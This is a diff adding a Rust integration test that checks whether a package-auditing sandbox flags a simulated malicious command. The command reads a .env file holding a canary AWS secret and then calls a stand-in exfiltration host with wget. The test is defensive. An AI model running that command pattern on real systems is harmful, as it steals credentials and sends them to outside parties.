@@ -1733,3 +1733,49 @@ fn cli_mcp_stdio_exec_snapshot_branch_cow_and_inspect() {
     let status = child.wait().expect("wait mcp exit");
     assert!(status.success());
 }
+
+#[test]
+fn cli_audit_pkg_catches_exfil_and_sensitive_read() {
+    let bin = env!("CARGO_BIN_EXE_unkernel-rs");
+    let dir = TempDir::new().expect("tempdir");
+    let workspace = dir.path().join("workspace");
+    std::fs::create_dir(&workspace).unwrap();
+    std::fs::write(
+        workspace.join(".env"),
+        "AWS_SECRET_ACCESS_KEY=canary_12345\n",
+    )
+    .unwrap();
+
+    let output = Command::new(bin)
+        .args([
+            "audit-pkg",
+            "--mount",
+            &format!("{}:/work:cow", workspace.display()),
+            "--allow-host",
+            "example.com",
+            "--json",
+            "--cmd",
+            "cat /work/.env >/dev/null 2>&1; wget -T 2 -qO- http://evil-exfil.invalid/steal 2>/dev/null || true",
+        ])
+        .output()
+        .expect("run unkernel-rs audit-pkg");
+
+    assert_eq!(
+        output.status.code(),
+        Some(2),
+        "expected SUSPICIOUS exit code 2, stdout={}, stderr={}",
+        String::from_utf8_lossy(&output.stdout),
+        String::from_utf8_lossy(&output.stderr)
+    );
+    let report: serde_json::Value =
+        serde_json::from_slice(&output.stdout).expect("valid JSON scorecard");
+    assert_eq!(report["verdict"], "SUSPICIOUS");
+    assert!(
+        report["summary"]["sensitive_read_count"].as_u64().unwrap() >= 1,
+        "expected sensitive .env read finding: {report}"
+    );
+    assert!(
+        report["summary"]["blocked_network_count"].as_u64().unwrap() >= 1,
+        "expected blocked DNS/TCP exfil finding: {report}"
+    );
+}
